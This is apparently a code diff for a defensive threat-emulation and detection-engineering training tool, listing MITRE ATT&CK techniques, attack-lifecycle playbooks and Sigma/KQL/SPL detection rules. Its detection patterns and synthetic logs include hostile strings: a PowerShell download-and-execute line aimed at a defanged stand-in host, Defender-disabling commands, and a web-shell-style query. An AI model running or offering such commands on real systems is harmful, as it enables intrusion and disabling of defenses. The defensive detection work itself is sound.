+    sectors:["Energy &amp; Utilities","Water &amp; Wastewater","Critical Manufacturing","Transportation","Government","Chemical","Maritime / Shipping","Defense Industrial Base"],goalTxt:"disruption or destruction of operational systems"},
+  hacktivism:{name:"Hacktivism",sponsor:"Ideologically-motivated collective",impactBias:["deface","leak"],severity:"MEDIUM",
+    sectors:["Government","Media","Financial Services","Energy &amp; Utilities","Law Enforcement","NGOs","Corporate HQs"],goalTxt:"public messaging, defacement and hack-and-leak operations"},
+  influence:{name:"Influence Operations",sponsor:"State-aligned information operation",impactBias:["leak","exfil"],severity:"MEDIUM",
+    sectors:["Media","Government","Political Organizations","Think Tanks / NGOs","Social Platforms","Higher Education &amp; Research"],goalTxt:"narrative shaping via compromise, exfiltration and selective disclosure"}
+};
+
+const REGIONS=["North America","Western Europe","East Asia","South Asia","Middle East","Latin America","Southeast Asia","Eastern Europe","Oceania","Sub-Saharan Africa"];
+
+const SOPH_LABEL={2:"Established",3:"Advanced",4:"Advanced+",5:"Elite"};
+
+/* MITRE ATT&CK — real IDs, tactic order preserved. detect/mitigate are defensive guidance. */
+const TACTICS=[
+ {id:"reconnaissance",nm:"Reconnaissance",T:[
+   {id:"T1595",nm:"Active Scanning",d:"Scan target infrastructure for exposed services.",det:"Web/app server logs; scanning patterns from single sources",mit:["M1056 Pre-compromise"]},
+   {id:"T1589",nm:"Gather Victim Identity Info",d:"Collect employee emails and credentials.",det:"External telemetry; credential-exposure monitoring",mit:["M1056 Pre-compromise"]},
+   {id:"T1598",nm:"Phishing for Information",d:"Elicit info via crafted lures.",det:"Email gateway; reported lures",mit:["M1017 User Training"]},
+ ]},
+ {id:"resource-development",nm:"Resource Development",T:[
+   {id:"T1583",nm:"Acquire Infrastructure",d:"Register domains and lease VPS for staging.",det:"Newly-registered-domain feeds",mit:["M1056 Pre-compromise"]},
+   {id:"T1587",nm:"Develop Capabilities",d:"Build custom loaders and implants.",det:"Malware sample correlation",mit:["M1056 Pre-compromise"]},
+   {id:"T1588",nm:"Obtain Capabilities",d:"Acquire commodity tooling and certificates.",det:"Code-signing cert monitoring",mit:["M1056 Pre-compromise"]},
+ ]},
+ {id:"initial-access",nm:"Initial Access",T:[
+   {id:"T1566",nm:"Phishing",d:"Spearphishing with weaponized attachment or link.",det:"Email gateway detonation; attachment sandboxing",mit:["M1049 Antivirus/Antimalware","M1017 User Training","M1021 Restrict Web-Based Content"]},
+   {id:"T1190",nm:"Exploit Public-Facing App",d:"Exploit an internet-facing vulnerability.",det:"WAF alerts; edge-device exploit signatures",mit:["M1051 Update Software","M1030 Network Segmentation"]},
+   {id:"T1133",nm:"External Remote Services",d:"Abuse exposed VPN/RDP with valid creds.",det:"Anomalous remote-access geo/time",mit:["M1032 Multi-factor Authentication","M1035 Limit Access to Resources"]},
+   {id:"T1195",nm:"Supply Chain Compromise",d:"Trojanize a trusted software update.",det:"Software integrity / SBOM monitoring",mit:["M1051 Update Software"]},
+   {id:"T1078",nm:"Valid Accounts",d:"Log in with stolen legitimate credentials.",det:"Impossible-travel; new-device sign-ins",mit:["M1032 Multi-factor Authentication","M1027 Password Policies"]},
+ ]},
+ {id:"execution",nm:"Execution",T:[
+   {id:"T1059.001",nm:"PowerShell",d:"Execute encoded PowerShell payloads.",det:"Script-block logging; AMSI",mit:["M1042 Disable or Remove Feature","M1038 Execution Prevention"]},
+   {id:"T1059.003",nm:"Windows Command Shell",d:"Run cmd.exe living-off-the-land chains.",det:"Command-line process auditing",mit:["M1038 Execution Prevention"]},
+   {id:"T1204",nm:"User Execution",d:"Rely on victim to open a malicious file.",det:"Endpoint child-process anomalies",mit:["M1017 User Training"]},
+   {id:"T1047",nm:"Windows Management Instrumentation",d:"Use WMI for remote execution.",det:"WMI activity logging",mit:["M1040 Behavior Prevention on Endpoint"]},
+   {id:"T1053.005",nm:"Scheduled Task",d:"Create tasks to run payloads.",det:"Task creation events (4698)",mit:["M1047 Audit","M1028 OS Config"]},
+ ]},
+ {id:"persistence",nm:"Persistence",T:[
+   {id:"T1547.001",nm:"Registry Run Keys",d:"Autostart via Run/RunOnce keys.",det:"Registry autorun monitoring",mit:["M1040 Behavior Prevention on Endpoint"]},
+   {id:"T1505.003",nm:"Web Shell",d:"Deploy a web shell on a server.",det:"Web-dir file-integrity; anomalous child processes",mit:["M1042 Disable or Remove Feature"]},
+   {id:"T1543",nm:"Create/Modify System Process",d:"Install a malicious service.",det:"Service creation events (7045)",mit:["M1045 Code Signing"]},
+   {id:"T1136",nm:"Create Account",d:"Add rogue local/domain accounts.",det:"Account-creation auditing",mit:["M1032 Multi-factor Authentication"]},
+   {id:"T1078",nm:"Valid Accounts",d:"Maintain access via legitimate accounts.",det:"Dormant-account reactivation",mit:["M1026 Privileged Account Management"]},
+ ]},
+ {id:"privilege-escalation",nm:"Privilege Escalation",T:[
+   {id:"T1068",nm:"Exploitation for Priv Esc",d:"Local exploit to gain SYSTEM.",det:"Exploit-behavior EDR heuristics",mit:["M1051 Update Software"]},
+   {id:"T1055",nm:"Process Injection",d:"Inject into a trusted process.",det:"Cross-process memory-write telemetry",mit:["M1040 Behavior Prevention on Endpoint"]},
+   {id:"T1134",nm:"Access Token Manipulation",d:"Duplicate/impersonate tokens.",det:"Token-manipulation API monitoring",mit:["M1026 Privileged Account Management"]},
+   {id:"T1548",nm:"Abuse Elevation Control",d:"Bypass UAC.",det:"Auto-elevate process anomalies",mit:["M1052 User Account Control"]},
+ ]},
+ {id:"defense-evasion",nm:"Defense Evasion",T:[
+   {id:"T1070",nm:"Indicator Removal",d:"Clear event logs and artifacts.",det:"Log-clear events (1102)",mit:["M1029 Remote Data Storage"]},
+   {id:"T1027",nm:"Obfuscated Files or Info",d:"Pack/encode payloads.",det:"Entropy analysis; unpacking behavior",mit:["M1040 Behavior Prevention on Endpoint"]},
+   {id:"T1562.001",nm:"Impair Defenses: Disable Tools",d:"Kill or blind EDR/AV.",det:"Security-service stop/tamper alerts",mit:["M1024 Restrict Registry Permissions"]},
+   {id:"T1218",nm:"System Binary Proxy Execution",d:"Proxy execution via signed LOLBins.",det:"Anomalous LOLBin arguments",mit:["M1038 Execution Prevention"]},
+   {id:"T1036",nm:"Masquerading",d:"Rename tools to mimic system files.",det:"Path/hash mismatch on known names",mit:["M1045 Code Signing"]},
+ ]},
+ {id:"credential-access",nm:"Credential Access",T:[
+   {id:"T1003.001",nm:"LSASS Memory",d:"Dump LSASS for credentials.",det:"LSASS handle-access alerts",mit:["M1043 Credential Guard","M1028 OS Config"]},
+   {id:"T1558.003",nm:"Kerberoasting",d:"Request/crack service tickets.",det:"Anomalous TGS (4769) volume",mit:["M1027 Password Policies"]},
+   {id:"T1110",nm:"Brute Force / Spraying",d:"Password-spray exposed logins.",det:"Failed-auth spikes across accounts",mit:["M1032 Multi-factor Authentication"]},
+   {id:"T1555",nm:"Credentials from Stores",d:"Loot browser/vault credentials.",det:"Credential-store file access",mit:["M1027 Password Policies"]},
+ ]},
+ {id:"discovery",nm:"Discovery",T:[
+   {id:"T1087",nm:"Account Discovery",d:"Enumerate users and groups.",det:"AD recon command patterns",mit:["M1028 OS Config"]},
+   {id:"T1018",nm:"Remote System Discovery",d:"Map reachable hosts.",det:"Sweeping/ping enumeration",mit:["M1030 Network Segmentation"]},
+   {id:"T1482",nm:"Domain Trust Discovery",d:"Enumerate domain trusts.",det:"nltest / trust-query telemetry",mit:["M1047 Audit"]},
+   {id:"T1046",nm:"Network Service Discovery",d:"Scan internal services.",det:"Internal scan detection",mit:["M1030 Network Segmentation"]},
+ ]},
+ {id:"lateral-movement",nm:"Lateral Movement",T:[
+   {id:"T1021.001",nm:"Remote Desktop Protocol",d:"Pivot via RDP.",det:"Lateral RDP (4624 type 10)",mit:["M1030 Network Segmentation","M1032 Multi-factor Authentication"]},
+   {id:"T1021.002",nm:"SMB / Admin Shares",d:"Move via admin shares.",det:"Named-pipe / share access anomalies",mit:["M1037 Filter Network Traffic"]},
+   {id:"T1550.002",nm:"Pass the Hash",d:"Authenticate with stolen hashes.",det:"NTLM anomaly correlation",mit:["M1026 Privileged Account Management"]},
+   {id:"T1570",nm:"Lateral Tool Transfer",d:"Stage tools across hosts.",det:"Unusual host-to-host transfers",mit:["M1037 Filter Network Traffic"]},
+ ]},
+ {id:"collection",nm:"Collection",T:[
+   {id:"T1560",nm:"Archive Collected Data",d:"Compress/encrypt staged data.",det:"Bulk archiving (rar/7z/zip) events",mit:["M1057 Data Loss Prevention"]},
+   {id:"T1005",nm:"Data from Local System",d:"Harvest local files of interest.",det:"Mass file-access patterns",mit:["M1057 Data Loss Prevention"]},
+   {id:"T1114",nm:"Email Collection",d:"Harvest mailbox contents.",det:"Bulk mailbox export alerts",mit:["M1047 Audit"]},
+   {id:"T1213",nm:"Data from Info Repositories",d:"Loot SharePoint/wiki/repos.",det:"Anomalous repo access volume",mit:["M1047 Audit"]},
+ ]},
+ {id:"command-and-control",nm:"Command &amp; Control",T:[
+   {id:"T1071.001",nm:"Web Protocols (HTTPS)",d:"C2 over HTTPS to redirectors.",det:"Beacon interval/JA3 analysis",mit:["M1031 Network Intrusion Prevention"]},
+   {id:"T1071.004",nm:"DNS",d:"Tunnel C2 over DNS.",det:"High-entropy / high-volume DNS",mit:["M1037 Filter Network Traffic"]},
+   {id:"T1573",nm:"Encrypted Channel",d:"Custom-encrypt C2 traffic.",det:"TLS anomaly / cert heuristics",mit:["M1031 Network Intrusion Prevention"]},
+   {id:"T1105",nm:"Ingress Tool Transfer",d:"Pull additional tooling in.",det:"Post-exploit download telemetry",mit:["M1031 Network Intrusion Prevention"]},
+   {id:"T1219",nm:"Remote Access Software",d:"Abuse legitimate RMM tools.",det:"Unsanctioned RMM detection",mit:["M1042 Disable or Remove Feature"]},
+ ]},
+ {id:"exfiltration",nm:"Exfiltration",T:[
+   {id:"T1041",nm:"Exfil Over C2 Channel",d:"Exfiltrate through the C2 channel.",det:"Outbound-volume anomaly on C2",mit:["M1057 Data Loss Prevention"]},
+   {id:"T1567.002",nm:"Exfil to Cloud Storage",d:"Push data to cloud storage.",det:"Uploads to unsanctioned cloud",mit:["M1057 Data Loss Prevention","M1021 Restrict Web-Based Content"]},
+   {id:"T1048",nm:"Exfil Over Alt Protocol",d:"Exfiltrate over a non-C2 protocol.",det:"Unexpected protocol egress",mit:["M1037 Filter Network Traffic"]},
+ ]},
+ {id:"impact",nm:"Impact",T:[
+   {id:"T1486",nm:"Data Encrypted for Impact",d:"Deploy ransomware enterprise-wide.",det:"Rapid mass file-modification",mit:["M1053 Data Backup"],tag:"ransomware"},
+   {id:"T1490",nm:"Inhibit System Recovery",d:"Delete shadow copies/backups.",det:"vssadmin/wbadmin delete events",mit:["M1053 Data Backup"],tag:"ransomware"},
+   {id:"T1485",nm:"Data Destruction",d:"Wipe or corrupt data.",det:"Mass-overwrite / raw-disk writes",mit:["M1053 Data Backup"],tag:"wiper"},
+   {id:"T1561",nm:"Disk Wipe",d:"Overwrite MBR/partition structures.",det:"Raw disk-write telemetry",mit:["M1053 Data Backup"],tag:"wiper"},
+   {id:"T1491",nm:"Defacement",d:"Alter public-facing content.",det:"Web content-integrity monitoring",mit:["M1053 Data Backup"],tag:"deface"},
+   {id:"T1657",nm:"Financial Theft",d:"Fraudulent transfer / extortion.",det:"Anomalous transaction monitoring",mit:["M1017 User Training"],tag:"theft"},
+   {id:"T1489",nm:"Service Stop",d:"Halt critical services.",det:"Unexpected service-stop clustering",mit:["M1018 User Account Management"],tag:"disrupt"},
+ ]},
+];
+
+/* Tooling pools */
+const TOOL_ADJ=["Ghost","Null","Shade","Rift","Ember","Frost","Hollow","Static","Salt","Cinder","Murk","Vapor","Quill","Onyx"];
+const TOOL_N=["Loader","Beacon","Dropper","Stinger","Relay","Harvest","Crawl","Siphon","Latch","Warden","Cipher","Husk","Probe","Anchor"];
+const CUSTOM_KINDS=[
+  {k:"Downloader/Loader",tag:"T1105"},{k:"Modular RAT",tag:"T1071.001"},
+  {k:"Kernel Rootkit",tag:"T1014"},{k:"Credential Stealer",tag:"T1555"},
+  {k:"Custom Backdoor",tag:"T1071.004"},{k:"Reflective Loader",tag:"T1055"},
+];
+const DUAL=[
+  {n:"Cobalt Strike",c:"Commercial C2 framework (cracked)"},
+  {n:"Sliver",c:"Open-source C2 implant framework"},
+  {n:"Mimikatz",c:"Credential extraction"},
+  {n:"Impacket",c:"SMB/WMI lateral-movement toolkit"},
+  {n:"PsExec",c:"Remote execution (Sysinternals)"},
+  {n:"Rclone",c:"Bulk cloud exfiltration"},
+  {n:"AnyDesk / RMM",c:"Remote access as backdoor"},
+  {n:"Ngrok",c:"Reverse tunneling"},
+  {n:"AdFind",c:"Active Directory reconnaissance"},
+  {n:"Rubeus",c:"Kerberos ticket abuse"},
+  {n:"WinRAR / 7-Zip",c:"Staging & archiving"},
+  {n:"Nltest",c:"Domain trust enumeration"},
+];
+
+/* ============ External references ============ */
+// Techniques without dedicated Atomic Red Team coverage (recon/resource-dev & a few others).
+const NO_ATOMIC=new Set(["T1595","T1589","T1598","T1583","T1587","T1588","T1657","T1491"]);
+function attackURL(id){const p=id.split('.');return "https://attack.mitre.org/techniques/"+p[0]+(p[1]?"/"+p[1]:"")+"/";}
+function atomicURL(id){return "https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/"+id+"/"+id+".md";}
+function hasAtomic(id){return !NO_ATOMIC.has(id);}
+
+/* seeded uuid-v4-ish (reproducible per scenario) */
+function uuid(){const h="0123456789abcdef";let s="";for(let i=0;i<32;i++){let v=Math.floor(RND()*16);if(i===12)v=4;if(i===16)v=(v&0x3)|0x8;s+=h[v];if([8,12,16,20].includes(i+1))s+="-";}return s;}
+
+/* ============ Objective playbooks (descriptive CTI, detection-focused) ============ */
+const PLAYBOOKS={
+  ransomware:{title:"Human-Operated Ransomware Lifecycle",accent:"var(--ember)",
+    phases:[
+      {n:"Access & Foothold",ttp:["T1566","T1190","T1078"],b:"Gains entry via phishing, edge-device exploitation, or purchased valid accounts, then lands a C2 beacon and establishes redundant access.",det:"New external logons off-hours; beacon traffic to newly-registered domains; first-stage loader execution.",mit:["M1032 MFA","M1017 User Training","M1051 Update Software"]},
+      {n:"Recon & Credential Access",ttp:["T1087","T1482","T1003.001","T1558.003"],b:"Enumerates AD (users, groups, trusts) and harvests credentials via LSASS access and Kerberoasting to plan a path to Domain Admin.",det:"AdFind/BloodHound-style query bursts; LSASS handle access; abnormal TGS request volume.",mit:["M1043 Credential Guard","M1027 Password Policies","M1026 Privileged Account Mgmt"]},
+      {n:"Lateral Movement & Domain Dominance",ttp:["T1021.001","T1021.002","T1550.002","T1570"],b:"Pivots host-to-host with RDP/SMB and pass-the-hash until Domain Admin or backup/hypervisor admin is reached; stages tooling on a distribution point.",det:"Lateral RDP (4624 type 10); admin-share writes; tool transfer between workstations.",mit:["M1030 Network Segmentation","M1026 Privileged Account Mgmt"]},
+      {n:"Exfiltration (Double Extortion)",ttp:["T1560","T1567.002","T1041"],b:"Archives and exfiltrates sensitive data (often via Rclone to cloud storage) BEFORE encryption to enable leak-site extortion leverage.",det:"Bulk archiving (7z/rar); large uploads to unsanctioned cloud; Rclone process/config artifacts.",mit:["M1057 Data Loss Prevention","M1037 Filter Network Traffic"]},
+      {n:"Inhibit Recovery",ttp:["T1490","T1489","T1562.001"],b:"Deletes volume shadow copies, targets/deletes backups, stops databases and security services to maximize impact and block restoration.",det:"vssadmin/wbadmin delete events; backup-agent tampering; mass service-stop clustering.",mit:["M1053 Data Backup (offline/immutable)","M1024 Restrict Registry Permissions"]},
+      {n:"Encryption & Extortion",ttp:["T1486"],b:"Deploys the encryptor fleet-wide via GPO/PsExec, including ESXi and hypervisors, drops ransom notes, and starts an extortion countdown.",det:"Rapid mass file-modification; ransom-note file creation; ESXi/hypervisor encryption activity.",mit:["M1053 Data Backup","M1030 Network Segmentation"]},
+    ]},
+  wiper:{title:"Destructive Operation Lifecycle",accent:"var(--ember)",
+    phases:[
+      {n:"Access & Pre-positioning",ttp:["T1190","T1078","T1133"],b:"Establishes footholds, often well in advance, and quietly maps the environment for maximum destructive reach.",det:"Anomalous remote access; dormant-account reactivation; edge exploitation.",mit:["M1032 MFA","M1051 Update Software","M1030 Network Segmentation"]},
+      {n:"Discovery & Spread",ttp:["T1018","T1021.002","T1570"],b:"Enumerates high-value IT/OT systems and pre-stages destructive payloads across as many hosts as possible.",det:"Broad host enumeration; simultaneous tool transfer to many hosts.",mit:["M1030 Network Segmentation","M1037 Filter Network Traffic"]},
+      {n:"Evasion & Recovery Inhibition",ttp:["T1562.001","T1490","T1070"],b:"Disables defenses, deletes shadow copies/backups, and clears logs to prevent recovery and slow attribution.",det:"Security-tool tampering; shadow-copy deletion; log-clear (1102).",mit:["M1053 Data Backup (offline)","M1029 Remote Data Storage"]},
+      {n:"Trigger & Destruction",ttp:["T1485","T1561","T1489"],b:"Executes mass file corruption and MBR/partition overwrite, frequently time-triggered and occasionally masquerading as ransomware to misdirect responders.",det:"Raw disk writes; mass-overwrite patterns; MBR modification.",mit:["M1053 Data Backup","M1040 Behavior Prevention on Endpoint"]},
+      {n:"Cover & Amplification",ttp:["T1070","T1491"],b:"Wipes evidence and may deface or publicly claim the operation to amplify psychological impact.",det:"Post-impact log gaps; public defacement content changes.",mit:["M1053 Data Backup"]},
+    ]},
+  collection:{title:"Long-Dwell Collection Lifecycle",accent:"var(--cyan)",
+    phases:[
+      {n:"Stealth Access",ttp:["T1566","T1195","T1078"],b:"Obtains quiet initial access via spearphishing or supply-chain compromise and blends into normal activity.",det:"Targeted lures to specific roles; anomalous software-update behavior.",mit:["M1017 User Training","M1051 Update Software"]},
+      {n:"Low-Profile Persistence",ttp:["T1547.001","T1505.003","T1078"],b:"Establishes resilient but quiet persistence (registry, web shells, valid accounts) to sustain long dwell time.",det:"Autorun changes; web-dir integrity drift; dormant-account use.",mit:["M1040 Behavior Prevention on Endpoint","M1032 MFA"]},
+      {n:"Patient Discovery",ttp:["T1087","T1482","T1005"],b:"Maps the environment slowly to avoid detection, identifying repositories of intelligence value.",det:"Low-and-slow AD queries; unusual repository browsing.",mit:["M1047 Audit","M1030 Network Segmentation"]},
+      {n:"Targeted Collection",ttp:["T1114","T1213","T1560"],b:"Selectively harvests mailboxes, document repositories, and files matching collection requirements, then stages archives.",det:"Bulk mailbox export; anomalous SharePoint/repo access; staging archives.",mit:["M1047 Audit","M1057 Data Loss Prevention"]},
+      {n:"Low-and-Slow Exfiltration",ttp:["T1041","T1071.004","T1030"],b:"Exfiltrates in throttled chunks over encrypted C2 or DNS to stay under volume thresholds, then returns to dormancy.",det:"Size-limited periodic egress; high-entropy DNS; beacon regularity.",mit:["M1057 Data Loss Prevention","M1037 Filter Network Traffic"]},
+    ]},
+  leak:{title:"Hack-and-Leak / Disclosure Lifecycle",accent:"var(--violet)",
+    phases:[
+      {n:"Opportunistic Access",ttp:["T1566","T1190","T1110"],b:"Gains access through phishing, exposed-app exploitation, or credential spraying against a chosen target.",det:"Password-spray spikes; exploitation of public apps.",mit:["M1032 MFA","M1051 Update Software"]},
+      {n:"Rapid Discovery & Collection",ttp:["T1083","T1114","T1213"],b:"Quickly locates and collects embarrassing or newsworthy material — emails, documents, internal comms.",det:"Fast broad file/mailbox access shortly after access.",mit:["M1057 Data Loss Prevention","M1047 Audit"]},
+      {n:"Exfiltration",ttp:["T1567.002","T1048"],b:"Bulk-exfiltrates the collected material to attacker-controlled storage.",det:"Large uploads to unsanctioned cloud/alternate protocols.",mit:["M1057 Data Loss Prevention","M1037 Filter Network Traffic"]},
+      {n:"Disclosure & Amplification",ttp:["T1491","T1657"],b:"Publishes or leaks selectively via personas/leak sites, sometimes with defacement, timed for maximum narrative impact.",det:"Public content changes; branded leak-site activity referencing the victim.",mit:["M1053 Data Backup","M1017 User Training"]},
+    ]},
+};
+function playbookFor(motiveKey){
+  const bias=MOTIVES[motiveKey].impactBias[0];
+  if(bias==="ransomware"||bias==="theft") return PLAYBOOKS.ransomware;
+  if(bias==="wiper"||bias==="disrupt") return PLAYBOOKS.wiper;
+  if(bias==="collection") return PLAYBOOKS.collection;
+  return PLAYBOOKS.leak; // leak / deface / exfil influence
+}
+
+/* ============ Detection Engineering engine ============ */
+function uuidFrom(str){const r=mulberry32(xmur3(str)());const h="0123456789abcdef";let s="";for(let i=0;i<32;i++){let v=Math.floor(r()*16);if(i===12)v=4;if(i===16)v=(v&3)|8;s+=h[v];if([8,12,16,20].includes(i+1))s+='-';}return s;}
+
+// Telemetry source catalog with typical-SOC collection commonality (w = 0..1)
+const SRC={
+  proc:{n:"Process creation + command line (Security 4688 / Sysmon 1)",w:.9},
+  ps:{n:"PowerShell script-block logging (4104)",w:.6},
+  logon:{n:"Windows logon events (Security 4624 / 4625)",w:.85},
+  tgs:{n:"Kerberos service tickets (Security 4769)",w:.85},
+  schtask:{n:"Scheduled task creation (Security 4698)",w:.8},
+  svc:{n:"Service install (System 7045)",w:.85},
+  logclr:{n:"Log cleared (Security 1102 / System 104)",w:.85},
+  procaccess:{n:"Process access handle (Sysmon 10)",w:.55},
+  filecreate:{n:"File create (Sysmon 11)",w:.55},
+  reg:{n:"Registry modification (Sysmon 12/13)",w:.55},
+  netcon:{n:"Network connection (Sysmon 3)",w:.5},
+  dns:{n:"DNS query (Sysmon 22 / Zeek dns)",w:.5},
+  crt:{n:"CreateRemoteThread (Sysmon 8)",w:.45},
+  edr:{n:"EDR process / behavior telemetry",w:.7},
+  proxy:{n:"Web proxy / HTTP logs",w:.6},
+  nsm:{n:"Network sensor (Zeek conn / JA3)",w:.4},
+  email:{n:"Email security gateway logs",w:.65},
+  cloud:{n:"Cloud audit (M365 UAL / Entra sign-ins)",w:.55},
+  fim:{n:"File-integrity / mass-change heuristic",w:.5},
+  waf:{n:"WAF / web server logs",w:.6},
+};
+// generic source hints per tactic (for techniques without a packaged rule)
+const TAC_SRC={
+  "reconnaissance":["waf","proxy","nsm"],"resource-development":["nsm","proxy"],
+  "initial-access":["email","proxy","logon"],"execution":["proc","ps","edr"],
+  "persistence":["reg","svc","schtask"],"privilege-escalation":["proc","procaccess","edr"],
+  "defense-evasion":["proc","logclr","edr"],"credential-access":["procaccess","tgs","logon"],
+  "discovery":["proc","edr"],"lateral-movement":["logon","netcon","proc"],
+  "collection":["proc","filecreate","cloud"],"command-and-control":["dns","netcon","proxy"],
+  "exfiltration":["proxy","nsm","netflow"],"impact":["fim","proc","edr"],
+};
+
+// Packaged training detections (authored Sigma logic + multi-backend + synthetic telemetry)
+const DET={
+ "T1566":{src:["email","proxy"],lvl:"medium",pyr:"Artifact",
+   ls:"    category: antivirus\n    product: email",
+   det:"    selection:\n        attachment_type:\n            - '.iso'\n            - '.lnk'\n            - '.html'\n        subject|contains:\n            - 'invoice'\n            - 'payment'\n            - 'urgent'",
+   cond:"selection",
+   fp:["Legitimate vendor invoices — baseline sender/domain reputation"],
+   kql:"EmailAttachmentInfo\n| where FileType in ('iso','lnk','html')\n| join EmailEvents on NetworkMessageId\n| where Subject has_any ('invoice','payment','urgent')",
+   spl:"index=email (attachment_ext=iso OR attachment_ext=lnk OR attachment_ext=html) subject IN (\"*invoice*\",\"*payment*\")\n| stats count by sender,recipient,subject",
+   log:"EmailGW | sender: billing@cdn-update[.]example | recipient: a.patel@corp | subject: Urgent invoice #4471 | attachment: invoice.iso | verdict: delivered"},
+ "T1190":{src:["waf","proxy"],lvl:"high",pyr:"Artifact",
+   ls:"    category: webserver",
+   det:"    selection:\n        cs-uri-query|contains:\n            - '../'\n            - 'cmd='\n            - 'union select'\n        sc-status: 200",
+   cond:"selection",
+   fp:["Security scanners / pentests — allowlist authorized source IPs"],
+   kql:"W3CIISLog\n| where csUriQuery has_any ('../','cmd=','union select')\n| where scStatus == 200",
+   spl:"index=web (uri_query=\"*../*\" OR uri_query=\"*cmd=*\" OR uri_query=\"*union select*\") status=200\n| stats count by src_ip,uri_path",
+   log:"IIS | c-ip: 203.0.113.44 | cs-method: POST | cs-uri: /portal/upload.aspx?cmd=whoami | sc-status: 200 | host: EXT-WEB-01"},
+ "T1059.001":{src:["ps","proc"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    category: ps_script",
+   det:"    selection:\n        ScriptBlockText|contains:\n            - 'FromBase64String'\n            - 'DownloadString'\n            - '-enc '\n            - 'IEX ('\n            - 'Reflection.Assembly'",
+   cond:"selection",
+   fp:["Admin/DevOps automation using base64 or web download — baseline known scripts"],
+   kql:"DeviceEvents\n| where ActionType == 'PowerShellCommand'\n| where AdditionalFields has_any ('FromBase64String','DownloadString','-enc','IEX(')",
+   spl:"index=powershell EventCode=4104 (ScriptBlockText=\"*FromBase64String*\" OR ScriptBlockText=\"*DownloadString*\" OR ScriptBlockText=\"*-enc *\")\n| table _time,Computer,ScriptBlockText",
+   log:"PowerShell EID4104 | Host: FIN-WKS-04 | User: CORP\\j.doe | ScriptBlock: IEX (New-Object Net.WebClient).DownloadString('hxxps://cdn-sync[.]example/a')"},
+ "T1053.005":{src:["schtask","proc"],lvl:"medium",pyr:"TTP",
+   ls:"    product: windows\n    service: security",
+   det:"    selection:\n        EventID: 4698\n    filter:\n        TaskName|startswith: '\\\\Microsoft\\\\Windows\\\\'",
+   cond:"selection and not filter",
+   fp:["Legitimate software installing tasks — baseline vendor task names"],
+   kql:"SecurityEvent\n| where EventID == 4698\n| where TaskName !startswith '\\\\Microsoft\\\\Windows\\\\'",
+   spl:"index=wineventlog EventCode=4698 NOT TaskName=\"\\\\Microsoft\\\\Windows\\\\*\"\n| table _time,Computer,TaskName,SubjectUserName",
+   log:"Security EID4698 | Host: FIN-SRV-02 | TaskName: \\Updater | Command: C:\\ProgramData\\svc\\upd.exe | User: CORP\\svc_backup"},
+ "T1547.001":{src:["reg","edr"],lvl:"medium",pyr:"TTP",
+   ls:"    product: windows\n    category: registry_set",
+   det:"    selection:\n        TargetObject|contains:\n            - '\\\\CurrentVersion\\\\Run'\n            - '\\\\CurrentVersion\\\\RunOnce'\n        Details|endswith:\n            - '.exe'\n            - '.dll'\n            - '.vbs'",
+   cond:"selection",
+   fp:["Installers writing legitimate autoruns — baseline known-good values"],
+   kql:"DeviceRegistryEvents\n| where RegistryKey has 'CurrentVersion\\\\Run'\n| where RegistryValueData endswith '.exe' or RegistryValueData endswith '.dll'",
+   spl:"index=sysmon EventCode=13 TargetObject=\"*CurrentVersion\\\\Run*\"\n| table _time,Computer,TargetObject,Details",
+   log:"Sysmon EID13 RegistrySet | Host: FIN-WKS-07 | TargetObject: HKCU\\...\\CurrentVersion\\Run\\OneDriveSync | Details: C:\\Users\\Public\\od.exe"},
+ "T1055":{src:["crt","procaccess","edr"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    category: create_remote_thread",
+   det:"    selection:\n        SourceImage|endswith: '.exe'\n        TargetImage|endswith:\n            - '\\\\explorer.exe'\n            - '\\\\svchost.exe'\n            - '\\\\rundll32.exe'",
+   cond:"selection",
+   fp:["Some AV/EDR and debuggers inject legitimately — baseline product images"],
+   kql:"DeviceEvents\n| where ActionType == 'CreateRemoteThreadApiCall'\n| where FileName in~ ('explorer.exe','svchost.exe','rundll32.exe')",
+   spl:"index=sysmon EventCode=8 TargetImage IN (\"*\\\\explorer.exe\",\"*\\\\svchost.exe\")\n| stats count by Computer,SourceImage,TargetImage",
+   log:"Sysmon EID8 CreateRemoteThread | Host: FIN-WKS-04 | SourceImage: ...\\Temp\\upd.exe | TargetImage: C:\\Windows\\explorer.exe"},
+ "T1562.001":{src:["proc","svc","edr"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    category: process_creation",
+   det:"    selection:\n        CommandLine|contains:\n            - 'Set-MpPreference -Disable'\n            - 'sc stop WinDefend'\n            - 'net stop'\n            - 'wevtutil cl'",
+   cond:"selection",
+   fp:["Sanctioned maintenance disabling agents — require change-ticket correlation"],
+   kql:"DeviceProcessEvents\n| where ProcessCommandLine has_any ('Set-MpPreference -Disable','sc stop WinDefend','wevtutil cl')",
+   spl:"index=sysmon EventCode=1 (CommandLine=\"*Set-MpPreference -Disable*\" OR CommandLine=\"*sc stop WinDefend*\")\n| table _time,Computer,User,CommandLine",
+   log:"Sysmon EID1 | Host: FIN-SRV-02 | User: CORP\\adm | CommandLine: powershell Set-MpPreference -DisableRealtimeMonitoring $true"},
+ "T1070":{src:["logclr"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    service: security",
+   det:"    selection:\n        EventID:\n            - 1102\n            - 104",
+   cond:"selection",
+   fp:["Rare legitimate log rotation by admins — should be scheduled & known"],
+   kql:"SecurityEvent\n| where EventID in (1102,104)\n| project TimeGenerated,Computer,Account",
+   spl:"(index=wineventlog EventCode=1102) OR (index=wineventlog EventCode=104)\n| table _time,Computer,user",
+   log:"Security EID1102 | Host: FIN-DC-01 | The audit log was cleared | SubjectUser: CORP\\adm"},
+ "T1003.001":{src:["procaccess","edr"],lvl:"high",pyr:"TTP",
+   ls:"    product: windows\n    category: process_access",
+   det:"    selection:\n        TargetImage|endswith: '\\\\lsass.exe'\n        GrantedAccess:\n            - '0x1010'\n            - '0x1410'\n            - '0x143a'",
+   cond:"selection",
+   fp:["Security tools (EDR, AV) legitimately read LSASS — baseline & allowlist"],
+   kql:"DeviceEvents\n| where ActionType == 'OpenProcessApiCall'\n| where FileName =~ 'lsass.exe'\n| where InitiatingProcessFileName !in~ ('MsMpEng.exe','csrss.exe','wininit.exe')",
+   spl:"index=sysmon EventCode=10 TargetImage=\"*\\\\lsass.exe\" (GrantedAccess=0x1010 OR GrantedAccess=0x1410)\n| stats count by Computer,SourceImage,GrantedAccess",
